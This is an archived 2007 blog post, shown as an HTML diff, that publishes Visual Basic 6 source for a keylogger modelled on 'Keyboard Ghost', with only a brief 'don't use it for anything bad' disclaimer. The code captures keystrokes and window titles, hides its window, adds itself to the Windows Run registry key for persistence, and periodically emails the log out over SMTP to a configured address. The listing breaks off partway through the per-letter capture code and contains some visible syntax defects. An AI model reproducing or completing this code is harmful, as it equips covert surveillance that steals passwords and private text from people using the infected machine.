@@ -1,0 +1,1402 @@
+<!doctype html>
+<html lang="en" data-theme="light">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="This is a program I wrote similar to Keyboard Ghost; take a look for yourselves. I wrote it out of boredom at night—don&rsquo;t use it for anything bad. …">
+  <meta name="author" content="William Long">
+  <title>Keyboard Ghost VB Version | Web &amp; Business</title>
+  <link rel="canonical" href="https://www.williamlong.org/info/archives/39.html">
+  <link rel="icon" href="../../images/favicon.svg" type="image/svg+xml">
+  <link rel="alternate" type="application/rss+xml" title="Web &amp; Business" href="../../info/rss.xml">
+  <meta property="og:title" content="Keyboard Ghost VB Version | Web &amp; Business">
+  <meta property="og:description" content="This is a program I wrote similar to Keyboard Ghost; take a look for yourselves. I wrote it out of boredom at night—don&rsquo;t use it for anything bad. …">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://www.williamlong.org/info/archives/39.html">
+  <meta property="og:image" content="https://www.williamlong.org/images/placeholder-map.svg">
+  <meta name="twitter:card" content="summary_large_image">
+  <link rel="stylesheet" href="../../theme/style.css">
+  <script>
+    try {
+      var saved = localStorage.getItem('moonlight-theme');
+      var systemDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
+      if (saved === 'dark' || (!saved && systemDark)) document.documentElement.dataset.theme = 'dark';
+    } catch (e) {}
+  </script>
+</head>
+<body>
+  <a class="skip-link" href="#main-content">Skip to content</a>
+  <header class="site-header">
+  <div class="header-inner">
+    <a class="brand" href="../../info/" aria-label="Web &amp; Business home">
+      <span class="brand-mark" aria-hidden="true">◐</span>
+      <span class="brand-text">Web &amp; Business</span>
+    </a>
+
+    <nav class="primary-nav" id="primary-nav" aria-label="Primary navigation">
+      <ul>
+        <li><a href="../../info/" aria-current="page">Home</a></li>
+        <li><a href="../../info/cat/news.html">News</a></li>
+        <li><a href="../../info/cat/reviews.html">Reviews</a></li>
+        <li><a href="../../info/cat/planning.html">Planning</a></li>
+        <li><a href="../../info/cat/design.html">Design</a></li>
+        <li><a href="../../info/cat/operations.html">Operations</a></li>
+        <li><a href="../../info/cat/seo.html">SEO</a></li>
+        <li><a href="../../info/cat/hosting.html">Hosting</a></li>
+      </ul>
+    </nav>
+
+    <div class="header-actions">
+      <a class="icon-button" href="#site-search" aria-label="Search this section" title="Search">
+        <svg viewBox="0 0 24 24" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M16.5 16.5 21 21"/></svg>
+      </a>
+      <button class="icon-button theme-toggle" type="button" aria-label="Toggle dark mode" title="Toggle dark mode">
+        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><path d="M20 14.5A8.5 8.5 0 0 1 9.5 4 8.5 8.5 0 1 0 20 14.5Z"/></svg>
+        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M2 12h2M20 12h2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M19.1 4.9l-1.4 1.4M6.3 17.7l-1.4 1.4"/></svg>
+      </button>
+      <button class="icon-button nav-toggle" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="primary-nav">
+        <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+  <div class="page-shell">
+    <main id="main-content" class="content-column">
+      <nav class="breadcrumbs" aria-label="Breadcrumb">
+  <a href="../../info/">Web &amp; Business</a>
+  <span aria-hidden="true">/</span>
+    <a href="../../info/cat/program.html">program</a>
+    <span aria-hidden="true">/</span>
+  <span aria-current="page">Keyboard Ghost VB Version</span>
+</nav>
+
+<article class="post">
+  <header class="post-header">
+    <p class="post-eyebrow"><a href="../../info/cat/program.html">program</a></p>
+    <h1>Keyboard Ghost VB Version</h1>
+    <p class="post-meta">
+      By William Long
+      <span aria-hidden="true">·</span>
+      <time datetime="2007-04-27">April 27, 2007</time>
+      <span aria-hidden="true">·</span>
+      29 min read
+    </p>
+  </header>
+
+  <div class="post-content"><p>This is a program I wrote similar to Keyboard Ghost; take a look for yourselves. I wrote it out of boredom at night—don&rsquo;t use it for anything bad.</p>
+<p>mCommon.bas</p>
+<p>Attribute VB_Name = &ldquo;mFuncation&rdquo;<br>
+&lsquo;Set hook<br>
+Public Function Hook(ByVal hWnd As Long)<br>
+&lsquo;Monitor all messages<br>
+&lsquo;Set subclass<br>
+lpPrevWndProc = SetWindowLong(hWnd, GWL_WNDPROC, AddressOf WindowProc)<br>
+End Function</p>
+<p>&lsquo;Uninstall hook<br>
+Public Sub UnHook(ByVal hWnd As Long)<br>
+&lsquo;Uninstall subclass<br>
+Call SetWindowLong(hWnd, GWL_WNDPROC, lpPrevWndProc)<br>
+End Sub</p>
+<p>&lsquo;Set the state of the CAPS key and NUMLOCK key to on<br>
+Public Function CAPSLOCKON() As Boolean<br>
+Static bInit As Boolean<br>
+Static bOn As Boolean<br>
+If Not bInit Then<br>
+While GetAsyncKeyState(VK_CAPITAL)<br>
+Wend<br>
+bOn = GetKeyState(VK_CAPITAL)<br>
+bInit = True<br>
+Else<br>
+If GetAsyncKeyState(VK_CAPITAL) Then<br>
+While GetAsyncKeyState(VK_CAPITAL)<br>
+DoEvents<br>
+Wend<br>
+bOn = Not bOn<br>
+End If<br>
+End If<br>
+CAPSLOCKON = bOn<br>
+End Function</p>
+<p>&lsquo;Get the title of a window<br>
+Public Function GetCaption(WindowHandle As Long) As String<br>
+Dim strBuffer As String, lngTextLength As Long<br>
+lngTextLength = GetWindowTextLength(WindowHandle)<br>
+strBuffer = String(lngTextLength, 0)<br>
+Call GetWindowText(WindowHandle, strBuffer, lngTextLength + 1)<br>
+GetCaption$ = strBuffer<br>
+End Function</p>
+<p>Function WindowProc(ByVal hw As Long, ByVal uMsg As Long, ByVal wParamAs Long, ByVal lParam As Long) As Long<br>
+WindowProc = CallWindowProc(lpPrevWndProc, hw, uMsg, wParam, lParam)<br>
+End Function</p>
+<p>mAPI.bas</p>
+<p>Attribute VB_Name = &ldquo;mAPI&rdquo;<br>
+&lsquo;Declare API<br>
+Declare Function CallWindowProc Lib &ldquo;user32&rdquo; Alias &ldquo;CallWindowProcA&rdquo; (ByVal lpPrevWndFunc As Long, ByVal hWnd As Long, ByVal Msg As Long, ByVal wParam As Long, ByVal lParam As Long) As Long<br>
+Declare Function SetWindowLong Lib &ldquo;user32&rdquo; Alias &ldquo;SetWindowLongA&rdquo; (ByVal hWnd As Long, ByVal nIndex As Long, ByVal dwNewLong As Long) As Long<br>
+Declare Function GetAsyncKeyState Lib &ldquo;user32&rdquo; (ByVal VKEY As Long) As Integer<br>
+Declare Function GetKeyState Lib &ldquo;user32&rdquo;(ByVal nVirtKey As Long) As Integer<br>
+Declare Function RegOpenKeyExA Lib &ldquo;advapi32.dll&rdquo; (ByVal hKey As Long, ByVal lpSubKey As String, ByVal ulOptions As Long, ByVal samDesired As Long, phkResult As Long) As Long<br>
+Declare Function RegSetValueExA Lib &ldquo;advapi32.dll&rdquo; (ByVal hKey As Long, ByVal lpValueName As String, ByVal Reserved As Long, ByVal dwType As Long, ByVal lpValue As String, ByVal cbData As Long) As Long<br>
+Declare Function RegCloseKey Lib &ldquo;advapi32.dll&rdquo; (ByVal hKey As Long) As Long<br>
+Declare Function GetForegroundWindow Lib &ldquo;user32.dll&rdquo; () As Long<br>
+Declare Function GetWindowText Lib &ldquo;user32&rdquo; Alias &ldquo;GetWindowTextA&rdquo; (ByVal hWnd As Long, ByVal lpString As String, ByVal cch As Long) As Long<br>
+Declare Function GetWindowTextLength Lib &ldquo;user32&rdquo; Alias &ldquo;GetWindowTextLengthA&rdquo; (ByVal hWnd As Long) As Long</p>
+<p>&lsquo;Declare constants<br>
+Const VK_CAPITAL = &amp;H14<br>
+Const REG As Long = 1<br>
+Const HKEY_LOCAL_MACHINE As Long = &amp;H80000002<br>
+Const HWND_TOPMOST = -1</p>
+<p>Const SWP_NOMOVE = &amp;H2<br>
+Const SWP_NOSIZE = &amp;H1</p>
+<p>Const flags = SWP_NOMOVE Or SWP_NOSIZE</p>
+<p>Const GWL_WNDPROC = -4</p>
+<p>frmMain.frm</p>
+<p>VERSION 5.00<br>
+Object = &ldquo;{F9043C88-F6F2-101A-A3C9-08002B2F49FB}#1.2#0&rdquo;; &ldquo;COMDLG32.OCX&rdquo;<br>
+Object = &ldquo;{3B7C8863-D78F-101B-B9B5-04021C009402}#1.2#0&rdquo;; &ldquo;RICHTX32.OCX&rdquo;<br>
+Object = &ldquo;{248DD890-BB45-11CF-9ABC-0080C7E7B78D}#1.0#0&rdquo;; &ldquo;MSWINSCK.OCX&rdquo;<br>
+Begin VB.Form frmMain<br>
+BorderStyle =1　&lsquo;Fixed Single<br>
+Caption =&ldquo;Keyboard Ghost - VB Version&rdquo;<br>
+ClientHeight=4305<br>
+ClientLeft =45<br>
+ClientTop=435<br>
+ClientWidth =6750<br>
+Icon=&ldquo;frmMain.frx&rdquo;:0000<br>
+LinkTopic=&ldquo;Form1&rdquo;<br>
+MaxButton=0&rsquo;False<br>
+MinButton=0&rsquo;False<br>
+ScaleHeight =4305<br>
+ScaleWidth =6750<br>
+StartUpPosition =3 &lsquo;Window Default<br>
+Begin VB.CheckBox chkShowForm<br>
+Caption =&ldquo;Enable the runtime settings form to appear&rdquo;<br>
+　Enabled =0&rsquo;False<br>
+　Height　=255<br>
+　Left=3000<br>
+　TabIndex=15<br>
+　Top =1920<br>
+　Width=2175<br>
+End<br>
+Begin MSWinsockLib.Winsock Winsock1<br>
+　Left=720<br>
+　Top =120<br>
+　_ExtentX=741<br>
+　_ExtentY=741<br>
+　_Version=393216<br>
+End<br>
+Begin VB.Timer Timer2<br>
+　Enabled =0&rsquo;False<br>
+　Interval=20000<br>
+　Left=5520<br>
+　Top =3360<br>
+End<br>
+Begin VB.Timer Timer1<br>
+　Enabled =0&rsquo;False<br>
+　Interval=1<br>
+　Left=5160<br>
+　Top =3360<br>
+End<br>
+Begin VB.CommandButton cmdExit<br>
+　Caption =&ldquo;Exit&rdquo;<br>
+　Height　=375<br>
+　Left=4800<br>
+　TabIndex=14<br>
+　Top =3840<br>
+　Width=975<br>
+End<br>
+Begin RichTextLib.RichTextBox txtKeyLog<br>
+　Height　=735<br>
+　Left=4080<br>
+　TabIndex=13<br>
+　Top =840<br>
+　Visible =0&rsquo;False<br>
+　Width=2415<br>
+　_ExtentX=4260<br>
+　_ExtentY=1296<br>
+　_Version=393217<br>
+　ScrollBars　=3<br>
+　DisableNoScroll =-1　&lsquo;True<br>
+　Appearance　=0<br>
+　TextRTF =$&ldquo;frmMain.frx&rdquo;:08CA<br>
+End<br>
+Begin VB.CommandButton cmdStart<br>
+　Caption =&ldquo;OK&rdquo;<br>
+　Height　=375<br>
+　Left=3480<br>
+　TabIndex=12<br>
+　Top =3840<br>
+　Width=1095<br>
+End<br>
+Begin VB.TextBox txtEmail<br>
+　Appearance　=0　&lsquo;Flat<br>
+　Enabled =0&rsquo;False<br>
+　Height　=270<br>
+　Left=2280<br>
+　TabIndex=11<br>
+　Top =3360<br>
+　Width=2655<br>
+End<br>
+Begin VB.TextBox txtPort<br>
+　Alignment=2　&lsquo;Center<br>
+　Appearance　=0　&lsquo;Flat<br>
+　Enabled =0&rsquo;False<br>
+　Height　=270<br>
+　Left=5280<br>
+　MaxLength=5<br>
+　TabIndex=9<br>
+　Text=&ldquo;25&rdquo;<br>
+　Top =2940<br>
+　Width=735<br>
+End<br>
+Begin VB.TextBox txtSmtp<br>
+　Appearance　=0　&lsquo;Flat<br>
+　Enabled =0&rsquo;False<br>
+　Height　=270<br>
+　Left=2280<br>
+　TabIndex=7<br>
+　Text=&ldquo;Localhost&rdquo;<br>
+　Top =2940<br>
+　Width=2655<br>
+End<br>
+Begin VB.CheckBox chkSendMail<br>
+　Caption =&ldquo;Whether to send the keylog to the automatic EMAIL by email&rdquo;<br>
+　Height　=375<br>
+　Left=240<br>
+　TabIndex=5<br>
+　Top =2400<br>
+　Width=4335<br>
+End<br>
+Begin VB.CheckBox chkStartup<br>
+　Caption =&ldquo;Whether to run automatically at startup&rdquo;<br>
+　Height　=255<br>
+　Left=240<br>
+　TabIndex=4<br>
+　Top =1920<br>
+　Width=2415<br>
+End<br>
+Begin VB.CommandButton cmdSavePath<br>
+　Appearance　=0　&lsquo;Flat<br>
+　Caption =&quot;&hellip;&quot;<br>
+　Enabled =0&rsquo;False<br>
+　Height　=255<br>
+　Left=3240<br>
+　TabIndex=3<br>
+　Top =1440<br>
+　Width=495<br>
+End<br>
+Begin VB.TextBox txtFilePath<br>
+　Appearance　=0　&lsquo;Flat<br>
+　Enabled =0&rsquo;False<br>
+　Height　=270<br>
+　Left=240<br>
+　TabIndex=2<br>
+　Top =1440<br>
+　Width=2895<br>
+End<br>
+Begin MSComDlg.CommonDialog cdgSaveFile<br>
+　Left=120<br>
+　Top =120<br>
+　_ExtentX=847<br>
+　_ExtentY=847<br>
+　_Version=393216<br>
+　DialogTitle =&ldquo;Save Keyboard Log File&rdquo;<br>
+　Filter　=&ldquo;Text Files (*.txt)|*.txt&rdquo;<br>
+　InitDir =&ldquo;c:&quot;<br>
+End<br>
+Begin VB.CheckBox chkSaveFile<br>
+　Caption =&ldquo;Whether to save records as a file&rdquo;<br>
+　Height　=255<br>
+　Left=240<br>
+　TabIndex=1<br>
+　Top =960<br>
+　Width=2295<br>
+End<br>
+Begin VB.Label lblEmail<br>
+　Alignment=2　&lsquo;Center<br>
+　AutoSize=-1　&lsquo;True<br>
+　Caption =&ldquo;Email:&rdquo;<br>
+　Enabled =0&rsquo;False<br>
+　Height　=180<br>
+　Left=1560<br>
+　TabIndex=10<br>
+　Top =3420<br>
+　Width=630<br>
+End<br>
+Begin VB.Label lblPort<br>
+　Alignment=2　&lsquo;Center<br>
+　AutoSize=-1　&lsquo;True<br>
+　Caption =&rdquo;:&quot;<br>
+　Enabled =0&rsquo;False<br>
+　Height　=180<br>
+　Left=5040<br>
+　TabIndex=8<br>
+　Top =3000<br>
+　Width=180<br>
+End<br>
+Begin VB.Label lblSmtp<br>
+　Alignment=2　&lsquo;Center<br>
+　AutoSize=-1　&lsquo;True<br>
+　Caption =&ldquo;Smtp Server:&rdquo;<br>
+　Enabled =0&rsquo;False<br>
+　Height　=180<br>
+　Left=1080<br>
+　TabIndex=6<br>
+　Top =3000<br>
+　Width=1080<br>
+End<br>
+Begin VB.Label lblAppName<br>
+　Alignment=2　&lsquo;Center<br>
+　AutoSize=-1　&lsquo;True<br>
+　Caption =&ldquo;Run Settings&rdquo;<br>
+　BeginProperty Font<br>
+Name=&ldquo;STCaiyun&rdquo;<br>
+Size=26.25<br>
+Charset =134<br>
+Weight =400<br>
+Underline=0&rsquo;False<br>
+Italic =0&rsquo;False<br>
+Strikethrough=0&rsquo;False<br>
+EndProperty<br>
+Height =540<br>
+Left=2310<br>
+TabIndex=0<br>
+Top =240<br>
+Width=2115<br>
+End<br>
+End<br>
+Attribute VB_Name = &ldquo;frmMain&rdquo;<br>
+Attribute VB_GlobalNameSpace = False<br>
+Attribute VB_Creatable = False<br>
+Attribute VB_PredeclaredId = True<br>
+Attribute VB_Exposed = False<br>
+&lsquo;Enumerate the various states of SMTP<br>
+Private Enum SMTP_State<br>
+MAIL_CONNECT<br>
+MAIL_HELO<br>
+MAIL_FROM<br>
+MAIL_RCPTTO<br>
+MAIL_DATA<br>
+MAIL_DOT<br>
+MAIL_QUIT<br>
+End Enum</p>
+<p>&lsquo;Declare variables<br>
+Dim strWindow As String<br>
+Dim strErrorFile As String<br>
+Dim m_State As SMTP_State</p>
+<p>Private Sub chkSaveFile_Click()<br>
+If chkSaveFile.Value = Checked Then<br>
+txtFilePath.Enabled = True<br>
+cmdSavePath.Enabled = True<br>
+Else<br>
+txtFilePath.Enabled = False<br>
+cmdSavePath.Enabled = False<br>
+End If<br>
+End Sub</p>
+<p>Private Sub chkSendMail_Click()<br>
+If chkSendMail.Value = Checked Then<br>
+lblSmtp.Enabled = True<br>
+txtSmtp.Enabled = True<br>
+lblPort.Enabled = True<br>
+txtPort.Enabled = True<br>
+lblEmail.Enabled = True<br>
+txtEmail.Enabled = True<br>
+Else<br>
+lblSmtp.Enabled = False<br>
+txtSmtp.Enabled = False<br>
+lblPort.Enabled = False<br>
+txtPort.Enabled = False<br>
+lblEmail.Enabled = False<br>
+txtEmail.Enabled = False<br>
+End If<br>
+End Sub</p>
+<p>Private Sub chkStartup_Click()<br>
+If chkStartup.Value= Checked Then<br>
+chkShowForm.Enabled = True<br>
+Else<br>
+chkShowForm.Enabled = False<br>
+End If<br>
+End Sub</p>
+<p>Private Sub cmdExit_Click()<br>
+Unload Me<br>
+End<br>
+End Sub</p>
+<p>Private Sub cmdSavePath_Click()<br>
+cdgSaveFile.ShowSave<br>
+txtFilePath.Text = cdgSaveFile.FileName<br>
+End Sub</p>
+<p>Private Sub cmdStart_Click()<br>
+Dim objWSHShell As Object<br>
+Set objWSHShell = CreateObject(&ldquo;WScript.Shell&rdquo;)<br>
+If chkSaveFile.Value = Checked Then<br>
+If txtFilePath.Text = &quot;&quot; Then<br>
+MsgBox &ldquo;Keyboard log file save directory is empty&rdquo;, vbOKOnly, &ldquo;Error&rdquo;<br>
+Exit Sub<br>
+End If<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SaveFile&rdquo;, &ldquo;True&rdquo;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;FilePath&rdquo;, txtFilePath.Text<br>
+Open txtFilePath.Text For Append As #1<br>
+Write #1, vbCrLf<br>
+Write #1, &ldquo;[Log start time: &quot; &amp; Now &amp; &ldquo;]&rdquo; &lsquo;Log recording start time<br>
+Write #1, String(50, &ldquo;-&rdquo;)<br>
+Close #1<br>
+Else<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SaveFile&rdquo;, &ldquo;False&rdquo;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;FilePath&rdquo;, &quot;&rdquo;<br>
+End If</p>
+<p>If chkSendMail.Value = Checked Then<br>
+If txtEmail.Text = &quot;&quot; Or txtSmtp.Text = &quot;&quot; Or txtPort.Text = &quot;&quot; Then<br>
+MsgBox &ldquo;Please fill in complete email information&rdquo;, vbOKOnly, &ldquo;Error&rdquo;<br>
+Exit Sub<br>
+End If<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SendMail&rdquo;, &ldquo;True&rdquo;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Smtp&rdquo;, txtSmtp.Text<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Port&rdquo;, txtPort.Text<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Email&rdquo;, txtEmail.Text<br>
+Else<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SendMail&rdquo;, &ldquo;False&rdquo;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Smtp&rdquo;, &quot;&quot;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Port&rdquo;, &quot;&quot;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Email&rdquo;, &quot;&quot;<br>
+End If<br>
+If chkStartup.Value = Checked Then<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;StartUp&rdquo;, &ldquo;True&rdquo;<br>
+objWSHShell.RegWrite &ldquo;HKLM\Software\Microsoft\Windows\CurrentVersion\Run\KeyGhost-VB&rdquo;, App.Path &amp; &ldquo;&quot; &amp; App.EXEName &amp; &ldquo;.EXE&rdquo;<br>
+If chkShowForm.Value = Checked Then<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;ShowForm&rdquo;, &ldquo;True&rdquo;<br>
+Else<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;ShowForm&rdquo;, &ldquo;False&rdquo;<br>
+End If<br>
+Else<br>
+objWSHShell.RegWrite &ldquo;HKLM\Software\Microsoft\Windows\CurrentVersion\Run\KeyGhost-VB&rdquo;, &quot;&rdquo;<br>
+SaveSetting App.EXEName, &ldquo;Setting&rdquo;, &ldquo;StartUp&rdquo;, &ldquo;False&rdquo;<br>
+End If<br>
+Timer1.Enabled = True<br>
+Timer2.Enabled = True<br>
+Me.Visible = False<br>
+End Sub</p>
+<p>Private Sub Form_Load()<br>
+&lsquo;If the program is already running, do not run this program again<br>
+If App.PrevInstance = True Then<br>
+Unload Me<br>
+End<br>
+End If</p>
+<p>Hook Me.hWnd</p>
+<p>If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SaveFile&rdquo;) = &ldquo;True&quot;Then<br>
+chkSaveFile.Value = Checked<br>
+txtFilePath.Enabled = True<br>
+cmdSavePath.Enabled = True<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;FilePath&rdquo;) &lt;&gt; &quot;&rdquo; Then<br>
+txtFilePath.Text = GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;FilePath&rdquo;)<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;SendMail&rdquo;) = &ldquo;True&quot;Then<br>
+chkSendMail.Value = Checked<br>
+lblSmtp.Enabled = True<br>
+txtSmtp.Enabled = True<br>
+lblPort.Enabled = True<br>
+txtPort.Enabled = True<br>
+lblEmail.Enabled = True<br>
+txtEmail.Enabled = True<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Smtp&rdquo;) &lt;&gt; &quot;&rdquo; Then<br>
+txtSmtp.Text = GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Smtp&rdquo;)<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Port&rdquo;) &lt;&gt; &quot;&quot; Then<br>
+txtPort.Text = GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Port&rdquo;)<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Email&rdquo;) &lt;&gt; &quot;&quot; Then<br>
+txtEmail.Text = GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;Email&rdquo;)<br>
+End If<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;StartUp&rdquo;) = &ldquo;True&rdquo; Then<br>
+chkStartup.Value = Checked<br>
+If GetSetting(App.EXEName, &ldquo;Setting&rdquo;, &ldquo;ShowForm&rdquo;) = &ldquo;True&quot;Then<br>
+chkShowForm.Value = Checked<br>
+Me.Visible = True<br>
+Else<br>
+chkShowForm.Value = Checked<br>
+cmdStart_Click<br>
+End If<br>
+End If</p>
+<p>strWindow = GetCaption(GetForegroundWindow)<br>
+End Sub</p>
+<p>Private Sub Form_Unload(Cancel As Integer)<br>
+UnHook Me.hWnd<br>
+End Sub</p>
+<p>&lsquo;Write the keylog to a file or send it out by email every 20 seconds<br>
+Private Sub Timer2_Timer()</p>
+<p>If chkSaveFile.Value = Checked Then<br>
+Open txtFilePath.Text For Append As #1<br>
+Write #1, txtKeyLog.Text<br>
+Close #1</p>
+<p>&lsquo;Clear the contents of the RichTextBox control to free memory<br>
+txtKeyLog.Text = &quot;&rdquo;<br>
+End If</p>
+<p>If chkSendMail.Value = Checked Then<br>
+Winsock1.Connect Trim(txtSmtp.Text), CInt(txtPort.Text)<br>
+m_State = MAIL_CONNECT<br>
+End If<br>
+End Sub</p>
+<p>Private Sub txtPort_KeyPress(KeyAscii As Integer)<br>
+Select Case KeyAscii<br>
+Case 48 To 57<br>
+Case vbKeyBack, vbKeyTab<br>
+Case Else<br>
+KeyAscii = 0<br>
+End Select<br>
+End Sub</p>
+<p>Private Sub Winsock1_DataArrival(ByVal bytesTotal As Long)</p>
+<p>Dim strServerResponseAs String<br>
+Dim strResponseCode As String<br>
+Dim strDataToSendAs String<br>
+Winsock1.GetData strServerResponse<br>
+strResponseCode= Left(strServerResponse, 3)<br>
+If strResponseCode = &ldquo;250&rdquo; Or _<br>
+strResponseCode = &ldquo;220&rdquo; Or _<br>
+strResponseCode = &ldquo;354&rdquo; Then<br>
+Select Case m_State<br>
+Case MAIL_CONNECT<br>
+m_State = MAIL_HELO<br>
+strDataToSend = Trim(txtEmail.Text)<br>
+strDataToSend = Left(strDataToSend, _<br>
+InStr(1, strDataToSend, &ldquo;@&rdquo;) - 1)<br>
+Winsock1.SendData &ldquo;HELO &quot; &amp; strDataToSend &amp; vbCrLf<br>
+Case MAIL_HELO<br>
+m_State = MAIL_FROM<br>
+Winsock1.SendData &ldquo;MAIL FROM:&rdquo; &amp; &quot;&rdquo; &amp; vbCrLf<br>
+Case MAIL_FROM<br>
+m_State = MAIL_RCPTTO<br>
+Winsock1.SendData &ldquo;RCPT TO:&rdquo;&amp; Trim(txtEmail.Text) &amp; vbCrLf<br>
+Case MAIL_RCPTTO<br>
+m_State = MAIL_DATA<br>
+Winsock1.SendData &ldquo;DATA&rdquo; &amp; vbCrLf<br>
+Case MAIL_DATA<br>
+m_State = MAIL_DOT<br>
+Winsock1.SendData &ldquo;Subject:&rdquo; &amp; &ldquo;Keyboard Ghost - VB Version Keylogger File&rdquo; &amp; Now &amp; vbLf &amp; vbCrLf<br>
+Dim varLinesAs Variant<br>
+Dim varLine As Variant<br>
+Dim strMessage As String<br>
+strMessage = txtKeyLog.Text &amp; vbCrLf &amp; vbCrLf<br>
+Winsock1.SendData &ldquo;.&rdquo; &amp; vbCrLf<br>
+Case MAIL_DOT<br>
+m_State = MAIL_QUIT<br>
+Winsock1.SendData &ldquo;QUIT&rdquo; &amp;vbCrLf<br>
+Case MAIL_QUIT<br>
+Winsock1.Close<br>
+End Select<br>
+Else<br>
+Winsock1.Close<br>
+If Not m_State = MAIL_QUIT Then<br>
+strErrorFile = &ldquo;errorlog.txt&rdquo;<br>
+Open App.Path &amp; &ldquo;&quot; &amp; strErrorFile For Append As #2<br>
+Write #2, &ldquo;Mail sending error: &quot; &amp; Number &amp; Description &amp;vbCrLf<br>
+Close #2<br>
+End If<br>
+End If<br>
+End Sub</p>
+<p>Private Sub Winsock1_Error(ByVal Number As Integer, Description As String, ByVal Scode As Long, ByVal Source As String, ByVal HelpFile As String, ByVal HelpContext As Long, CancelDisplay As Boolean)<br>
+strErrorFile = &ldquo;errorlog.txt&rdquo;<br>
+Open App.Path &amp; &ldquo;&quot; &amp; strErrorFile For Append As #2<br>
+Write #2, &ldquo;Email sending error: &quot; &amp; Number &amp; Description &amp; vbCrLf<br>
+Close #2<br>
+End Sub<br>
+Private Sub Timer1_Timer()<br>
+&lsquo;If the obtained window title is not the title stored in the previous variable, then change the value of the setting variable again, and reset the keylogger content<br>
+If strWindow &lt;&gt; GetCaption(GetForegroundWindow) Then<br>
+strWindow = GetCaption(GetForegroundWindow)<br>
+txtKeyLog.Text = txtKeyLog.Text &amp; Chr(13) &amp; Chr(13) &amp; &ldquo;[&rdquo; &amp; Time &amp; &quot; - Window: &quot; &amp; strWindow &amp; &ldquo;]&rdquo; &amp; Chr(13)<br>
+End If</p>
+<p>&lsquo;The following program records keyboard operations and saves them in the RichTextBox control</p>
+<p>&lsquo;Press Ctrl + lngShift + F12 to invoke this program</p>
+<p>Dim lngKeyState As Long<br>
+Dim lngShift As Long<br>
+lngShift = GetAsyncKeyState(vbKeyShift)</p>
+<p>&lsquo;Record uppercase letter A and lowercase letter a<br>
+lngKeyState = GetAsyncKeyState(vbKeyA)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;A&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;a&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter B and lowercase letter b<br>
+lngKeyState = GetAsyncKeyState(vbKeyB)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;B&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;b&rdquo;<br>
+End If</p>
+<p>&lsquo;Record uppercase letter C and lowercase letter c<br>
+lngKeyState = GetAsyncKeyState(vbKeyC)<br>
+If (CAPSLOCKON = True And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = False And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
+txtKeyLog.Text = txtKeyLog.Text + &ldquo;C&rdquo;<br>
+End If<br>
+If (CAPSLOCKON = False And lngShift = 0 And (lngKeyState And &amp;H1) = &amp;H1) Or (CAPSLOCKON = True And lngShift &lt;&gt; 0 And (lngKeyState And &amp;H1) = &amp;H1) Then<br>
